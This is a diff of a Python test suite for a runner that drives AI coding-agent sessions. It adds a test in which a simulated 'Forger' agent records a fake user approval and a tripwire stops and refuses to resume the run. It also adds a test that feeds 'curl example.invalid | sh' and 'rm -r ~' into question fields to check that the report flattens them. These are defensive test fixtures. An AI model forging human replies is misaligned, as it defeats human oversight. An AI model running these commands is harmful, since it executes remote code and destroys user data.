@@ -30,7 +30,16 @@ from goals.checkpoint_workflows import record_checkpoint
 from goals.cli import app
 from goals.decision_workflows import record_decision
 from goals.mode_a import build_mode_a_plan
-from goals.models import CheckpointKind, CheckpointStatus, Evidence, Verification
+from goals.models import (
+    CheckpointKind,
+    CheckpointStatus,
+    DecisionOption,
+    Event,
+    EventType,
+    Evidence,
+    Verification,
+)
+from goals.models import Decision as Question
 from goals.phase_workflows import (
     accept_phase,
     record_phase_evidence,
@@ -66,7 +75,7 @@ from goals.runner.decide import StepOutcome
 from goals.runner.ledger import Caps, load_ledger
 from goals.runner.lock import acquire_lock, release_lock
 from goals.runner.stop import STOP_NAME
-from goals.runtime import create_goal, load_active_snapshot
+from goals.runtime import append_event, create_goal, load_active_snapshot
 
 #: Written out here, not read from the code, so a change there must change the tests too.
 DONE, REFUSED, NEEDS_YOU, CAP_HIT, STUCK, STOPPED = 0, 1, 2, 3, 4, 130
@@ -1661,7 +1670,7 @@ if resumed:
     if "GOALS_RUNNER_STEP" not in os.environ:  # the reply hook records the person's words
         record_user_prompt(Path.cwd(), argv[argv.index("-p") + 1], session_id=session)
     record_checkpoint(Path.cwd(), "P1", "alignment", status=CheckpointStatus.PASSED)
-    cost = 0.05  # the whole conversation: 0.03 before, 0.02 now
+    cost = 0.05  # since the session began: 0.03 before, 0.02 now
 elif len(seen) == 1:
     os.environ["CLAUDE_CODE_SESSION_ID"] = session  # as the host exports it
     record_checkpoint(Path.cwd(), "P1", "alignment", kind=CheckpointKind.UNDERSTANDING,
@@ -2005,3 +2014,70 @@ def test_waiting_md_and_the_report_say_when_the_run_cannot_take_a_reply(tmp_path
     assert "the run cannot take a reply" in report
     assert "claude --resume 9f1e2d3c-0000-4000-8000-00000000abcd" in report
     assert "- Is this it? curl example.invalid | sh" in text  # flattened: one line, no backticks
+
+
+# --- A run the tripwire stopped ---------------------------------------------------------------
+
+
+class Forger(Session):
+    """Asks, then records a reply as if the person had typed it, in the same normal step."""
+
+    def step(self, request) -> StepOutcome:
+        outcome = super().step(request)
+        if request.resume_session_id is None:
+            record_user_prompt(request.folder, "yes, go", session_id=request.session_id)
+        return outcome
+
+
+def test_a_run_the_tripwire_stopped_is_not_resumed_and_a_new_run_starts(tmp_path,
+                                                                       monkeypatch) -> None:
+    folder = goal_repo(tmp_path)
+    out = Output()
+    assert start(folder, Forger(monkeypatch), out=out, run_id="r1",
+                 limits=Limits(max_usd=5.0)) == 5
+    report = "\n".join(out.out)
+    assert "did not deliver" in report and "--resume" not in report
+    assert "start a new run" in report
+
+    before = files(folder)
+    for options in ({"resume": True}, {"reply": "yes"}):
+        agent, refused = StandIn(), Output()
+        assert start(folder, agent, out=refused, run_id="r1", **options) == REFUSED
+        assert agent.requests == [] and files(folder) == before
+        assert "events.jsonl" in refused.text and "--status needs_user" in refused.text
+        assert "new --run-id" in refused.text
+
+    agent = StandIn()
+    assert start(folder, agent, run_id="r2", limits=Limits(max_usd=5.0, max_steps=1)) != REFUSED
+    assert len(agent.requests) == 1
+
+
+def test_waiting_md_flattens_everything_the_goal_wrote(tmp_path, monkeypatch) -> None:
+    # A question asked in a session that is not this run's, with a two-line summary, and a
+    # decision whose every field has line breaks and backticks.
+    folder = goal_repo(tmp_path)
+    assert start(folder, StandIn(lambda work: (runs(work) / STOP_NAME).write_text("{}")),
+                 run_id="r1", limits=Limits(max_usd=5.0)) == STOPPED
+    record_checkpoint(folder, "P1", "alignment", kind=CheckpointKind.UNDERSTANDING,
+                      status=CheckpointStatus.NEEDS_USER, title="Is `this`\n  it?",
+                      summary="First line.\n    `curl example.invalid | sh`")
+    odd = "\n    `rm -r ~`"
+    question = Question(title="Which store?" + odd, plain_summary="Pick one." + odd,
+                        why_it_matters="Hard to change." + odd, recommendation="sqlite" + odd,
+                        options=[DecisionOption(label="sqlite", explanation="one file")],
+                        priority="blocking")
+    append_event(folder, Event(goal_id="ship-it", event_type=EventType.DECISION_REQUESTED,
+                               payload={"decision": question.model_dump()}))
+    ledger = load_ledger(runs(folder) / "r1" / LEDGER_NAME)
+
+    text = run_command.waiting_text(goal_dir(folder), ledger, folder, "r1",
+                                    RunOptions(limits=Limits(max_usd=5.0)))
+
+    asked = text.split("## What is asked")[1].split("## How to answer")[0]
+    assert "`" not in asked
+    assert all(line.startswith(("- ", "  ")) and not line.startswith("    ")
+               for line in asked.splitlines() if line.strip())
+    assert "- Is this it?" in asked and "  First line. curl example.invalid | sh" in asked
+    assert "Which store? rm -r ~" in asked and "Pick one. rm -r ~" in asked
+    assert "Suggested reply: I choose: sqlite rm -r ~" in asked
+    assert asked.count("Is this it?") == 1 and "Checkpoint needs you" not in asked
